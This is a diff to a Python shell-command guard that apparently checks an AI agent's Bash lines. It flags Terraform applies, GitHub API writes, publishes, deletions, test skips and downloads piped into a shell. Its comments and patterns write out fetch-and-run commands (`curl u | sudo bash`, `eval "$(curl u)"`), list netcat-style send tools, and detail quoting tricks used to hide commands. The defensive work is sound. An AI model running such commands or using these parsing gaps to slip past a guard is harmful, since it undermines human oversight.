             continue
@@ -1017,6 +1212,30 @@ INFRA_VALUE = {"-f", "--file", "-p", "--project-name", "--project-directory", "-
                "--context", "-H", "--host"}
 
 
+# `terraform apply` options whose value is the next word (the `=` form is one word).
+TF_VALUE = {"-var", "-var-file", "-target", "-replace", "-state", "-state-out", "-backup", "-lock-timeout", "-parallelism"}
+
+
+def applies_plan(rest):
+    """`terraform|tofu apply` with an operand past its options: a saved plan file, which applies without a prompt."""
+    k = next((j for j, x in enumerate(rest) if not x.startswith("-")), None)  # the subcommand: the first word past the options
+    if k is None or rest[k] != "apply":
+        return False
+    ended = skip = False
+    for x in rest[k + 1:]:
+        if skip:
+            skip = False
+        elif not ended and x == "--":
+            ended = True
+        elif REDIRECT_WORD.match(x):
+            skip = REDIRECT_WORD.fullmatch(x) is not None
+        elif not ended and x.startswith("-") and len(x) > 1:
+            skip = x in TF_VALUE
+        else:
+            return True
+    return False
+
+
 def infra(words, pos=None):
     """A command from INFRA in command position, also after RUNNERS."""
     for i in starts(words) if pos is None else pos:
@@ -1029,6 +1248,11 @@ def infra(words, pos=None):
         name, rest = words[i].rsplit("/", 1)[-1], words[i + 1:]
         ops = [x for k, x in enumerate(rest) if not x.startswith("-") and (k == 0 or rest[k - 1] not in INFRA_VALUE)]
         flags = {x.split("=")[0] for x in rest if x.startswith("-")}
+        if name == "vercel" and any(x == "--target=production" or (x == "--target" and rest[k + 1:k + 2] == ["production"])
+                                    for k, x in enumerate(rest)):  # `--prod` in its other spelling
+            return True
+        if name in ("terraform", "tofu") and applies_plan(rest):
+            return True
         for cmd, sub, need in INFRA:
             n = len(sub)
             if name == cmd and any(tuple(ops[k:k + n]) == sub for k in range(len(ops) - n + 1)) and (need is None or need & flags):
@@ -1074,15 +1298,39 @@ REMOTE = {"docker", "podman", "nerdctl", "docker-compose", "kubectl", "oc", "ssh
 # `drop` or `truncate` as a word of its own: not `dropbox`, `drop.sql`, `--add-drop-table`.
 SQL_DROP = re.compile(r"(?<![\w.-])(?:drop|truncate)(?![\w.-])", re.I)
 FETCHERS = {"curl", "wget"}
-# A shell that reads its script from a pipe; `SHELL` is `$SHELL` once a view drops the `$`.
-RUN_SHELL = re.compile(r"(ba|z|da|k|mk|a|c|tc)?sh|fish|yash|oksh|pdksh|SHELL", re.I)
+# A shell that reads its script from a pipe, also by a versioned name (`ksh93`, `zsh5.9`); `SHELL` is `$SHELL` once a
+# view drops the `$`.
+RUN_SHELL = re.compile(r"(?:(?:ba|z|da|k|mk|a|c|tc)?sh|fish|yash|oksh|pdksh)[0-9.]*|SHELL", re.I)
 # The interpreters parallel-lanes names (lanes.py INTERPRETERS) that read a program from stdin, with no argument or `-`.
 RUN_INTERP = re.compile(r"python[0-9.]*|pypy[0-9.]*|perl|ruby|node(?:js)?|php|lua(?:jit)?|osascript|pwsh|powershell|tclsh|wish|rscript")
-# `gh api` endpoints where a write merges, moves a ref, runs or reruns a workflow, or changes a secret or variable.
-GH_API_WRITE = re.compile(r"(?:^|/)(?:pulls/[^/]+/merge|merges|git/refs(?:/.*)?|actions/workflows/[^/]+/dispatches"
-                          r"|contents/.+|branches/[^/]+/protection(?:/.*)?|rulesets(?:/.*)?|collaborators/[^/]+|keys|hooks(?:/.*)?"
-                          r"|actions/(?:runs|jobs)/[^/]+/rerun(?:-failed-jobs)?|(?:[^?]*/)?(?:secrets|variables)(?:/[^/?]*)?)/?"
-                          r"(?:\?.*)?$")
+# `gh api` endpoints where a write merges, moves a ref, runs or reruns a workflow (also a repository_dispatch),
+# creates or edits a release, or changes a secret or variable.
+GH_ENDPOINT_MAX = 1024  # a longer endpoint asks: it is no API path, and a pattern search over it would not be linear
+
+
+def gh_write_endpoint(endpoint):
+    """Whether a `gh api` endpoint (query and fragment cut) ends in one of the paths above: its `/`-split segments are
+    compared, so the check is linear (a `(?:[^?]*/)?` prefix over 65000 `a/` took over 30 s)."""
+    if len(endpoint) > GH_ENDPOINT_MAX:
+        return True
+    segs = endpoint.split("#", 1)[0].split("?", 1)[0].split("/")
+    if len(segs) > 1 and segs[-1] == "":
+        segs.pop()
+    n, last = len(segs), segs[-1]
+    tail = lambda k: segs[-k] if n >= k else None  # noqa: E731 - the k-th segment from the end
+    return (
+        (n >= 3 and tail(3) == "pulls" and bool(tail(2)) and last == "merge")
+        or last in ("merges", "dispatches", "keys", "releases")
+        or (tail(2) == "releases" and last.isdecimal() and last.isascii())
+        or (n >= 4 and tail(4) == "actions" and tail(3) == "workflows" and bool(tail(2)) and last == "dispatches")
+        or any(segs[k] == "git" and segs[k + 1] == "refs" for k in range(n - 1))
+        or any(s == "contents" for s in segs[:-1])
+        or any(segs[k] == "branches" and bool(segs[k + 1]) and segs[k + 2] == "protection" for k in range(n - 2))
+        or "rulesets" in segs or "hooks" in segs
+        or (tail(2) == "collaborators" and bool(last))
+        or (n >= 4 and tail(4) == "actions" and tail(3) in ("runs", "jobs") and bool(tail(2))
+            and last in ("rerun", "rerun-failed-jobs"))
+        or last in ("secrets", "variables") or tail(2) in ("secrets", "variables"))
 # A view drops braces (`mutation{mergePullRequest` is one word), so only the end is bounded.
 GH_GRAPHQL = re.compile(r"(?:mergePullRequest|enablePullRequestAutoMerge|addPullRequestReview|submitPullRequestReview"
                         r"|mergeBranch|updateRefs?|deleteRef|createCommitOnBranch|(?:update|delete)BranchProtectionRule)"
@@ -1116,7 +1364,7 @@ def gh_api(rest):
         return "gh-api-delete"
     if method not in ("PUT", "POST", "PATCH"):
         return None
-    if GH_API_WRITE.search(endpoint):
+    if gh_write_endpoint(endpoint):
         return "gh-api-write"
     if re.fullmatch(r"(?:.*/)?pulls/[^/]+/reviews(?:/[^/]+/events)?/?", endpoint) and any(
             x.lower() == "event=approve" for x in rest):
@@ -1253,7 +1501,7 @@ def classes(words, pos=None):
         for cmd, sub, reason, rule in CLASSES:
             if name == cmd and tuple(ops[:len(sub)]) == sub:
                 return reason, rule
-        if name == "yarn" and ops[:1] == ["workspace"] and ops[2:3] == ["publish"]:
+        if name == "yarn" and ops[:1] == ["workspace"] and (ops[2:3] == ["publish"] or ops[2:4] == ["npm", "publish"]):
             return "publish", "npm-publish"
         if name == "aws" and ops[:2] == ["s3", "rm"] and "--recursive" in flags:
             return "cloud", "aws-s3-rm"
@@ -1386,16 +1634,70 @@ def reads_program(name, args):
     return i >= len(args) or args[i] in ("-", "/dev/stdin", "/dev/fd/0") or maybe_value
 
 
+# The opening quote of an argument of a shell, `eval`, `source` or `.`; every quantifier is bounded. A path may hold the
+# quote the search before it ended at (`a"/bin/sh "`), so with a path a quote starts the word too.
+ARG_QUOTE = re.compile(r"""(?:(?:^|[\s;&|(`])(?:\S{0,200}/)?|["']\S{0,200}/)(?:eval|source|\.|(?:ba|z|da|k|mk|a|c|tc)?sh|fish)(?=\s)[^;&|\n"']{0,200}["']""", re.I)
+FETCH_WORD = re.compile(r"(?:curl|wget)(?=\s)", re.I)
+SUBST_OPEN = re.compile(r"\$\(|`")
+CLOSING = {'"': re.compile(r'(?<!\\)(?:\\\\)*(")'), "'": re.compile("(')")}
+
+
+def arg_download(line):
+    """A download substituted anywhere in the quoted argument of a shell (`bash -c "set -e; $(curl u)"`), read from the raw
+    line, since the views hold no quotes. The argument ends at its own closing quote, so a quote of the other kind, or an
+    escaped one, is part of it. Linear: the substitutions and the closing quotes are each found once for the whole line,
+    then looked up per opening quote; a body matched from every opening quote is quadratic when `\"` opens and continues."""
+    opens = set()  # where each `$(` or backquote that runs curl or wget starts
+    for m in FETCH_WORD.finditer(line):
+        i = m.start()
+        if i and line[i - 1] == "/":  # `$(/usr/bin/curl`: the substitution opens in the path, or before it
+            word = re.split(r"\s", line[max(0, i - 202):i])[-1]
+            i -= len(word)
+            opens.update(i + x.start() for x in SUBST_OPEN.finditer(word))
+        before = line[max(0, i - 10):i].rstrip()
+        i -= len(line[max(0, i - 10):i]) - len(before)
+        if before.endswith("`"):
+            opens.add(i - 1)
+        elif before.endswith("$("):
+            opens.add(i - 2)
+    if not opens:
+        return False
+    opens, k = sorted(opens), 0
+    closes = {}  # quote: [the positions of its closing quotes, the index of the first one not yet passed]
+    m = ARG_QUOTE.search(line)
+    while m:
+        at, quote = m.end(), line[m.end() - 1]
+        m = ARG_QUOTE.search(line, at - 1)
+        while k < len(opens) and opens[k] < at:
+            k += 1
+        if k == len(opens):
+            return False
+        if quote not in closes:
+            closes[quote] = [[x.start(1) for x in CLOSING[quote].finditer(line)], 0]
+        ends, c = closes[quote]
+        while c < len(ends) and ends[c] < at:
+            c += 1
+        closes[quote][1] = c
+        if c == len(ends) or opens[k] < ends[c]:
+            return True
+    return False
+
+
 def runs_download(line):
     """`curl`/`wget` piped into a shell (`curl u | sudo bash`) or handed to one (`bash <(curl u)`, `eval "$(curl u)"`)."""
     parts = re.split(r"([;&|()`])", line.replace("&&", ";").replace("||", ";").replace("|&", "|"))
     piped, before = False, []
+    groups = []  # one entry per open `(` or `{`: whether a pipe feeds the group, so each command in it up to the close reads it
     for k in range(0, len(parts), 2):
         words = split_words(parts[k])
         delim = parts[k - 1] if k else ""
-        # `curl u | (sh)`: the bracket right after the pipe keeps the pipe.
+        if delim == ")" and groups:
+            groups.pop()
+        # `curl u | (sh)`: the bracket right after the pipe keeps the pipe; a command later in the group keeps it too.
         if delim != "|" and not (delim == "(" and not before):
-            piped = False
+            piped = bool(groups and groups[-1])
+        if delim == "(" or BRACE_OPEN in parts[k]:
+            groups.append(piped or bool(groups and groups[-1]))
         pos = exec_positions(words)
         names = [words[i].rsplit("/", 1)[-1] for i in pos]
         if piped and any(RUN_SHELL.fullmatch(n) for n in names):
@@ -1413,12 +1715,39 @@ def runs_download(line):
                 return True
             piped = True
         before = words
+        if BRACE_CLOSE in parts[k] and groups:
+            groups.pop()
     return False
 
 
 # A test file of the project; one under node_modules/, vendor/ or .venv/ is a dependency's.
-TEST_PATH = re.compile(r"^(?!(?:.*/)?(?:node_modules|vendor|\.venv)/).*?"
-                       r"(?:(^|/)(tests?|__tests__|specs?)(/|$)|\.(test|spec|cy)\.[^/]+$|(^|/)test_[^/]*\.py$|_test\.go$)")
+TEST_PATH_MAX = 4096  # a longer operand asks: it is no real path, and the check over it must stay linear
+TEST_DIRS = {"tests", "test", "__tests__", "spec", "specs"}
+DEP_DIRS = {"node_modules", "vendor", ".venv"}
+
+
+class TestPath:
+    """The test-file pattern as segment comparisons, so a name of many `.test.` pieces costs one pass (a regex was quadratic)."""
+    __test__ = False
+
+    @staticmethod
+    def search(path):
+        if len(path) > TEST_PATH_MAX:
+            return True
+        parts = path.split("/")
+        base = parts[-1]
+        if any(p in DEP_DIRS for p in parts[:-1]):
+            return False
+        if any(p in TEST_DIRS for p in parts):
+            return True
+        pieces = base.split(".")
+        for i in range(1, len(pieces) - 1):  # `.test.`, `.spec.` or `.cy.` with something after it
+            if pieces[i] in ("test", "spec", "cy") and (i + 2 < len(pieces) or pieces[-1] != ""):
+                return True
+        return ((base.startswith("test_") and base.endswith(".py") and len(base) >= 8) or base.endswith("_test.go"))
+
+
+TEST_PATH = TestPath()
 # A marker that skips or focuses a test (`it.skip(`, `@pytest.mark.skip`, Rust's `#[ignore]`); `model.fit(` is none.
 SKIP_MARK = re.compile(r"\b(?:it|test|describe)\.(?:skip|skipIf|fixme)\(|(?<![\w.])(?:xit|xtest|xdescribe|fit|fdescribe)\(|"
                        r"\.only\(|@pytest\.mark\.(?:skip|xfail)|pytest\.skip\(|@unittest\.skip|@Disabled|@Ignore|\bt\.Skip|"
@@ -1451,20 +1780,41 @@ def drops_tests(words, pos=None):
 
 # Facts about the Bash line that a view no longer shows (it drops `$`), set by main() before the scan.
 LINE = {"cwd": None, "tmpdir": False, "cd": True, "vars": True, "pushvar": True, "elsewhere": True, "pushcfg": True,
-        "substvar": True}
+        "substvar": True, "spaced": False, "dlsub": False}
 # Only `$TMPDIR`/`${TMPDIR}` before `/` or the word's end name the temp root; `${TMPDIR:-x}` is any other expansion.
 TMPDIR_REF = re.compile(r"\$(?:TMPDIR|\{TMPDIR\})(?=[/\s'\";&|()<>`]|\\[\"ntr]|$)")
 # A push whose own command holds `$` or a backquote: the views drop `$`, so its refspec cannot be read.
-PUSH_VAR = re.compile(r"\bpush\b(?:[^;&|\\$`]|\\(?!n))*[$`]")
+# Each command is read once from its first `push` (a pattern tried from every `push` was quadratic on `push push …`).
+PUSH_WORD = re.compile(r"\bpush\b")
+PUSH_END = re.compile(r"[;&|]|\\n")
+EXPANSION = re.compile(r"[$`]")
+# `git` in a view, then `--git-dir` or `--work-tree` anywhere after it: searched once from the first `git`.
+GIT_START = re.compile(r"(?:^|[\s/])git(?=\s)")
+GIT_ELSEWHERE = re.compile(r"\s(?:--git-dir|--work-tree)(?:[\s=]|$)")
+
+
+def push_var(cmd):
+    """A push whose own command (up to `;`, `&`, `|` or a newline) holds `$` or a backquote after it."""
+    for piece in PUSH_END.split(cmd):
+        m = PUSH_WORD.search(piece)
+        if m and EXPANSION.search(piece, m.end()):
+            return True
+    return False
+
+
+def git_elsewhere(view_text):
+    """`git` with `--git-dir` or `--work-tree` after it: the push may not be cwd's repository's."""
+    m = GIT_START.search(view_text)
+    return m is not None and GIT_ELSEWHERE.search(view_text, m.end()) is not None
 # A file-descriptor copy (`2>&1`, `>&2`, `<&0`, `2>&-`): one redirect word whose target is attached.
-FD_DUP = re.compile(r"(\d*[<>])&(\d+-?|-)(?=[\s;&|()`]|$)")
+FD_DUP = re.compile(r"((?:(?<!\d)\d+)?[<>])&(\d+-?|-)(?=[\s;&|()`]|$)")
 # A redirect or pipe holding `&` left after FD_DUP (`&>`, `>& file`, `|&`): it splits an rm's words, so it asks.
-AMP_REDIRECT = re.compile(r"[<>]&|&>|\|&")
+AMP_REDIRECT = re.compile(r"[<>][&\x02]|[&\x02]>|\|&")
 # Commands that hand an `rm` after them operands the line does not show (stdin, `:::` lists, find's matches).
 FEEDERS = {"xargs", "parallel", "-exec", "-execdir"}
 # Directories a tool regenerates: `rm -rf` of one inside the working directory passes when git ignores it.
 REGEN = {"node_modules", ".venv", "dist", "build", ".next", "target", "__pycache__"}
-REDIRECT_WORD = re.compile(r"\d*(?:>>?|<<?|>\||<>)&?|&>>?")
+REDIRECT_WORD = re.compile(r"\d*(?:>>?|<<?|>\||<>)[&\x02\x03]?|[&\x02]>>?")
 
 
 def temp_roots():
@@ -1545,8 +1895,8 @@ def removes(words, at, fed, closed=False):
             elif REDIRECT_WORD.match(x):
                 skip = REDIRECT_WORD.fullmatch(x) is not None  # the operator alone: its target is the next word
             elif not ended and x.startswith("-") and len(x) > 1:
-                rec = rec or long(x, "--recursive") or cluster_has(x, "rR")
-                rmf = rmf or long(x, "--force") or cluster_has(x, "f")
+                rec = rec or long(x, "--recursive", 3) or cluster_has(x, "rR")
+                rmf = rmf or long(x, "--force", 3) or cluster_has(x, "f")
             else:
                 ops.append(x)
         fed_ops = any(w.rsplit("/", 1)[-1] in FEEDERS for w in words[:i])
@@ -1580,8 +1930,7 @@ def current_branch(dirs=()):
     if d not in BRANCH:
         BRANCH[d] = None
         if os.path.isdir(d):
-            code, out = devos().run_git("-C", d, "symbolic-ref", "--short", "-q", "HEAD", timeout=git_timeout())
-            BRANCH[d] = out.decode("utf-8", "replace").strip() if code == 0 else None
+            BRANCH[d] = git_out(d, "symbolic-ref", "--short", "-q", "HEAD") or None
     return BRANCH[d]
 
 
@@ -1709,8 +2058,13 @@ def shell_fed(line):
             if sep == ")" and groups:
                 groups.pop()
             piped = False
+        if BRACE_OPEN in parts[k]:  # `{ cd /; sh; }`: the braces group like `(`
+            groups.append(piped or bool(groups and groups[-1]))
+        closes = BRACE_CLOSE in parts[k] and bool(groups)
         words = split_words(parts[k])
         if not words:
+            if closes:
+                groups.pop()
             continue
         pos = exec_positions(words)
         substituted = parts[k].rstrip().endswith("<") and parts[k + 1:k + 2] == ["("]
@@ -1719,6 +2073,8 @@ def shell_fed(line):
                 fed or substituted or any(w.startswith("<<<") for w in words)):
             return True
         piped = False
+        if closes:
+            groups.pop()
     return False
 
 
@@ -1833,7 +2189,7 @@ def scan(line):
         yield "data", "redis-flush"
     if gh_mutates(line):
         yield "publish", "gh-api-graphql"
-    if runs_download(line):
+    if runs_download(line) or LINE["dlsub"]:
         yield "remote-code", "curl-pipe-shell"
 
 
@@ -1922,21 +2278,164 @@ def git_writes(sub, rest):
     return False
 
 
+ANSI_C = re.compile(r"\\(?:x([0-9a-fA-F]{1,2})|u([0-9a-fA-F]{1,4})|U([0-9a-fA-F]{1,8})|([0-7]{1,3})|c(.)|(.))", re.S)
+ANSI_C_BODY = re.compile(r"(?:[^\\']|\\.)*", re.S)
+ANSI_C_CHAR = {"a": "\a", "b": "\b", "e": "\x1b", "E": "\x1b", "f": "\f", "n": "\n", "r": "\r", "t": "\t", "v": "\v"}
+
+
+def ansi_c(body):
+    """The text of a `$'...'` body, its escapes decoded."""
+    def char(m):
+        hexa = m.group(1) or m.group(2) or m.group(3)
+        if hexa or m.group(4):
+            code = int(hexa, 16) if hexa else int(m.group(4), 8) & 255
+            return chr(code) if code <= 0x10ffff and not 0xd800 <= code < 0xe000 else "?"
+        if m.group(5):
+            return chr(ord(m.group(5)) & 31)
+        return ANSI_C_CHAR.get(m.group(6), m.group(6))
+    return ANSI_C.sub(char, body)
+
+
+# Commands that run the text of every argument.
+RUNS_ARGS = {"eval", "trap", "watch", "parallel"}
+
+
+def option_values(w):
+    """How many words a shell's short-option cluster takes: one per `o` or `O`, wherever it stands (`-coo a b`)."""
+    return w.count("o") + w.count("O") if re.fullmatch(r"[-+][a-zA-Z]+", w) else 0
+
+
+# The pieces of unquoted shell text: a descriptor copy (no separator), what ends a command, a group sign, blanks, a word.
+RUN_PIECE = re.compile(r"[<>]&|&>|([;&|\n])|([()`])|(\s+)|((?:\\.|[^\s;&|()`<>\\])+|[<>\\])", re.S)
+
+
+class RunText:
+    """Reads a command's words in order and tells whether the quoted text that comes next is run as shell text: the script
+    after a shell's own `-c` (past its options; not `python3 -c`), or an argument of RUNS_ARGS. Linear: no text is reread."""
+
+    def __init__(self):
+        self.word, self.shell = "", False
+        self.command()
+
+    def command(self):
+        self.lead, self.script, self.value, self.args, self.after = True, False, False, False, False
+
+    def end(self):
+        w, self.word = self.word, ""
+        if not w:
+            return
+        name = re.sub(r"[\\${}]", "", w).rsplit("/", 1)[-1].lower()
+        self.after = name == "eval"
+        if self.script:
+            if self.value:
+                self.value -= 1
+            elif w[0] in "-+":
+                self.value = option_values(w)  # `-o pipefail`
+            else:
+                self.script = False
+        elif self.shell and short(w, "c"):
+            self.script = True
+            self.value = option_values(w)  # `-co pipefail`, `-oc pipefail`: the script comes after
+        elif RUN_SHELL.fullmatch(name) or name == "su" or (re.search(r"[$`]", w) and not ASSIGN_WORD.fullmatch(w)):
+            self.shell = True  # a word that expands (`$B`, `"$(which bash)"`, also after `timeout 5`) may name a shell
+        if self.lead and name in RUNS_ARGS:
+            self.args = True
+        self.lead = self.lead and (name in PRECMD or name in KEYWORDS or name == "" or w[0] == "-" or ASSIGN_WORD.fullmatch(w) is not None)
+
+    def quoted(self, text):
+        """A quoted part of the current word."""
+        self.word += re.sub(r"\s", "_", text)
+        if len(self.word) > 256:  # a word built of many quoted parts: its first character and its end decide
+            self.word = self.word[0] + self.word[-64:]
+
+    def feed(self, text):
+        for m in RUN_PIECE.finditer(text):
+            if m.group(4):
+                self.word += m.group(4)
+                continue
+            self.end()
+            if m.group(1):
+                self.shell = False
+            if m.group(1) or m.group(2):
+                self.command()
+
+    def runs(self):
+        return self.args or (self.after and not self.word.strip("$")) or (
+            self.script and not self.value and self.word[:1] not in ("-", "+"))
+
+
+def shell_word(s, i):
+    """The text of the word that goes on at s[i], its quotes and escapes read, and the index after it; None when a quote is
+    unclosed or a double-quoted part holds a command substitution."""
+    out = []
+    while i < len(s):
+        c = s[i]
+        if c == "\\":
+            out.append(s[i + 1:i + 2])
+            i += 2
+        elif c == "'" or s.startswith("$'", i):
+            j = s.find("'", i + 1) if c == "'" else ANSI_C_BODY.match(s, i + 2).end()
+            if j < 0 or j >= len(s):
+                return None
+            out.append(s[i + 1:j] if c == "'" else ansi_c(s[i + 2:j]))
+            i = j + 1
+        elif c == '"':
+            m = QUOTED.match(s, i)
+            if not m or "$(" in m.group(0) or "`" in m.group(0):
+                return None
+            out.append(re.sub(r'\\(["\\$`])', r"\1", m.group(0)[1:-1]))
+            i = m.end()
+        elif re.match(r"[\s;&|()<>`]", c):
+            break
+        else:
+            out.append(c)
+            i += 1
+    return "".join(out), i
+
+
 def unquoted(cmd):
     """The command with quoted text unable to redirect; None when quoting is unclear, so the caller checks every view."""
-    try:
-        s = json.loads('"%s"' % cmd)
-    except ValueError:
+    s = decoded(cmd)
+    return None if s is None else unquoted_text(s)
+
+
+def unquoted_text(s):
+    """unquoted() of shell text no longer JSON-escaped."""
+    if re.search(r"<<<|\|\s*(\S*/)?(?:(?:ba|z|da|k|mk|a|c|tc)?sh|fish)[0-9.]*(\s|$)", s, re.I):
         return None
-    if re.search(r"<<<|\|\s*(\S*/)?(?:(?:ba|z|da|k|mk|a|c|tc)?sh|fish)(\s|$)", s, re.I):
-        return None
-    # ponytail: a 64-character tail, not all text so far (quadratic); a longer word is cut, lengthen if it matters.
-    out, i, tail, frag, shell, last = [], 0, "", "", False, 0
+    out, i, last, reader = [], 0, 0, RunText()
     while i < len(s):
         c = s[i]
         if c == "\\":
             out.append(s[i:i + 2])
             i += 2
+            continue
+        if c == "$" and s[i + 1:i + 2] == "$":  # the shell's pid: the quote after it is a plain one
+            i += 2
+            continue
+        if c in "'\"" or (c == "$" and s[i + 1:i + 2] == "'"):
+            reader.feed("".join(out[last:]))
+            last = len(out)
+            if reader.runs():  # whatever its quotes, the shell runs this text: its redirects count, by its own quoting
+                word = shell_word(s, i)
+                if word is None:
+                    return None
+                text, i = uncontinued(word[0], True), word[1]
+                inner = unquoted_text(text)
+                inner = re.sub("[\"']", "", text) if inner is None else inner
+                # a command of its own, so a `cd` in it is seen: a subshell after `-c`, in this shell after `eval`
+                out.append(" (%s) " % inner if reader.script else "; " + inner if reader.after else inner)
+                reader.quoted("x")
+                last = len(out)
+                continue
+        if c == "$" and s[i + 1:i + 2] == "'":  # `$'.ssh'`, `$'\x2essh'`: its text is part of the word, as below
+            j = ANSI_C_BODY.match(s, i + 2).end()
+            if j >= len(s):
+                return None
+            out.append(re.sub(r"[\s<>|;&()`]", "_", ansi_c(s[i + 2:j])))
+            reader.quoted(out[-1])
+            last = len(out)
+            i = j + 1
             continue
         if c == "'":
             j = s.find("'", i + 1)
@@ -1944,6 +2443,8 @@ def unquoted(cmd):
                 return None
             # The body stays part of its word (`~/'.ssh'/k`) and one word (`--jq '.a | .b'`): no blank or operator survives.
             out.append(re.sub(r"[\s<>|;&()`]", "_", s[i + 1:j]))
+            reader.quoted(out[-1])
+            last = len(out)
             i = j + 1
             continue
         if c == '"':
@@ -1955,14 +2456,10 @@ def unquoted(cmd):
             body = s[i + 1:j]
             if "$(" in body or "`" in body:
                 return None
-            # The shell runs the text after its own `-c` (not `python3 -c`) or after `eval`.
-            new = "".join(out[last:])
-            tail = (tail + re.sub(r"\s+", " ", new))[-64:]
-            words = re.split(r"[\s;&|()`]+", frag + new)
-            shell = shell or any(re.search(SHELL, w) for w in words)
-            run = re.search(r"(^|\s)eval\s*$", tail) or (re.search(r"(^|\s)-[a-zA-Z]*c\s*$", tail) and shell)
-            out.append(body if run else re.sub(r"[<>]", " ", body))
-            frag, last = words[-1][-64:], len(out) - 1
+            # One word, as a single-quoted body: a `&` or `;` in a URL must not cut its command (`curl "x?a&b" -d @f`).
+            out.append(re.sub(r"[\s<>|;&()]", "_", body))
+            reader.quoted(body)
+            last = len(out)
             i = j + 1
             continue
         out.append(c)
@@ -2065,7 +2562,8 @@ HEREDOC_OP = re.compile(r"<<(-?)[ \t]*(?:'(\w+)'|\"(\w+)\"|\\?(\w+))")
 
 
 def bodies(s):
-    """Quoted-delimiter heredoc bodies removed when every command is INERT; anything unclear leaves the command as is."""
+    """Heredoc bodies removed when every command is INERT: a quoted delimiter, or an unquoted one whose body holds nothing the
+    shell expands (`$`, a backquote, a backslash); anything unclear leaves the command as is."""
     if "<<" not in s:
         return s
     cuts, pending, stack, i, n = [], [], [], 0, len(s)
@@ -2106,14 +2604,14 @@ def bodies(s):
             continue
         elif s.startswith("<<", i):
             m = HEREDOC_OP.match(s, i)
-            if not m or m.group(4):  # an unquoted delimiter: the body is expanded, so it stays
+            if not m:
                 return s
-            pending.append((m.group(1), m.group(2) or m.group(3)))
+            pending.append((m.group(1), m.group(2) or m.group(3) or m.group(4), m.group(4) is not None))
             i = m.end()
             continue
         elif c == "\n" and pending:
             i += 1
-            for tabs, delim in pending:
+            for tabs, delim, expands in pending:
                 j = i
                 while True:
                     e = s.find("\n", j)
@@ -2123,6 +2621,8 @@ def bodies(s):
                     if e >= n:
                         return s
                     j = e + 1
+                if expands and re.search(r"[$`\\]", s[i:e]):  # an unquoted delimiter: the shell expands this body, so it stays
+                    return s
                 cuts.append((i, e))  # the body and the delimiter line; the newline after it stays
                 i = e + 1
             pending = []
@@ -2199,18 +2699,27 @@ def joined(cmd):
 
 def scratch(path):
     t = os.path.normpath(path)
-    return t in ("/dev/null", "/dev/stdout", "/dev/stderr") or t.startswith("/dev/fd/") or (t + "/").startswith(TEMP)
+    if t in ("/dev/null", "/dev/stdout", "/dev/stderr") or t.startswith("/dev/fd/"):
+        return True
+    if not (t + "/").startswith(TEMP):
+        return False
+    if t.startswith("TMPDIR"):  # a view's `$TMPDIR`: no directory to resolve
+        return True
+    # a link inside a temp root may lead out of it (`ln -s /repo /tmp/p`): the path counts where it resolves to
+    return (resolve(t) + "/").startswith(TEMP + ("/private/var/folders/", "/private/var/tmp/"))
+
+
+def redirect_files(line):
+    """The words a redirect writes; a descriptor copy (`2>&1`, `>&-`), `=>` and `->` are none."""
+    for m in re.finditer(r"(?<![<=-])>[>|]?\s*([&\x02\x03]?)\s*([^\s;&|()<>\x02\x03]*)", line):
+        word = m.group(2)
+        if word and not (m.group(1) and (word.isdigit() or word == "-")):
+            yield word
 
 
 def redirects(line):
-    """A redirect into a file that is not scratch; `=>` and `->` are none."""
-    for m in re.finditer(r"(?<![<=-])>[>|]?\s*(&?)([^\s;&|()<>]*)", line):
-        target = m.group(2)
-        if not target or (m.group(1) and (target.isdigit() or target == "-")):
-            continue
-        if not scratch(target):
-            return True
-    return False
+    """A redirect into a file that is not scratch."""
+    return any(not scratch(w) for w in redirect_files(line))
 
 
 def writes(line):
@@ -2235,14 +2744,23 @@ def writes(line):
                     # `-t dir` names the destination before the sources: ask rather than parse it.
                     if any(w.startswith("--target-directory") or short(w, "t") for w in words[i + 1:]):
                         return True
-                    args = args[-1:]
+                    # mv removes its sources, so each operand is written; with one, a feeder gives it the other
+                    # (`xargs -I{} mv {} /tmp/x`, whose `{}` a view drops)
+                    if name == "mv" and len(args) < 2:
+                        return True
+                    args = args if name == "mv" else args[-1:]
                 if not args or not all(scratch(a) for a in args):
                     return True
-            if name in ("sed", "perl") and any(
-                    w == "--in-place" or w.startswith("--in-place=") or re.match(r"-(?![MmI])[a-zA-Z]*i", w)
-                    for w in words[i + 1:]):  # perl's -M/-m/-I take a module or path (`-MList::Util`)
+            if name in ("sed", "gsed", "perl") and any(in_place(w) for w in words[i + 1:]):
                 return True
     return False
+
+
+def in_place(w):
+    """An in-place edit option of sed (`-i`, `-ni`, `--in-place`, GNU's `--in-p…` prefix of it, with or without `=suffix`) or perl
+    (`-pi`); perl's -M/-m/-I take a module or path (`-MList::Util`)."""
+    name = w.partition("=")[0]
+    return (len(name) >= 6 and "--in-place".startswith(name)) or re.match(r"-(?![MmI])[a-zA-Z]*i", w) is not None
 
 
 def rewrites(words, pos, allowed=frozenset()):
@@ -2257,14 +2775,15 @@ def rewrites(words, pos, allowed=frozenset()):
 
 
 def whole_tree(sub, rest):
-    """`git add` of the whole tree (ADD_ALL), or `git commit -a`/`--all` (also in a cluster such as `-am`)."""
+    """`git add` of the whole tree (ADD_ALL, an operand also normalized: `./`, `./.` and `src/..` are `.`), or `git commit
+    -a`/`--all` (also in a cluster such as `-am`)."""
     if sub == "add":
-        return bool(ADD_ALL & set(rest))
-    return sub == "commit" and any(w == "--all" or re.fullmatch(r"-[A-Za-z]*a[A-Za-z]*", w) for w in rest)
+        return bool(ADD_ALL & (set(rest) | {os.path.normpath(w) for w in rest if w and not w.startswith("-")}))
+    return sub == "commit" and any(w == "--all" or (LETTER_CLUSTER.fullmatch(w) is not None and "a" in w[1:]) for w in rest)
 
 
 def writer_git(line, name=None):
-    """rewrites() in any segment, past the agent's WRITER_GIT; its own redirects and file writes pass."""
+    """rewrites() in any segment, past the agent's WRITER_GIT."""
     allowed = WRITER_GIT.get(name, frozenset())
     for seg in re.split(r"[;&|()`]", line):
         words = split_words(seg)
@@ -2281,79 +2800,73 @@ NET_SEND = {"nc", "ncat", "netcat", "socat", "telnet", "ftp", "scp", "sftp", "rs
             "dig", "nslookup", "host"}
 # A shell expansion in a command's words: `$(...)`, a backtick, `${...}` or `$NAME`.
 EXPANDS = re.compile(r"\$\(|`|\$\{|\$[A-Za-z_]")
-# curl long options that send a body, a form, an upload or a file's content (`--data-binary`, `--form-string`).
-CURL_SEND = ("--data", "--json", "--form", "--upload-file", "--config", "--url-query", "--variable")
-# curl long options that write a file: outside scratch, a download into the tree.
-CURL_OUT = {"--output", "--dump-header", "--cookie-jar", "--trace", "--trace-ascii", "--stderr", "--output-dir",
-            "--libcurl"}
-# curl short options that take a value (the rest of the cluster, or the next word).
-CURL_VALUE = set("AbcCdDeEFHKmoPQrtTuUwxXYyz")
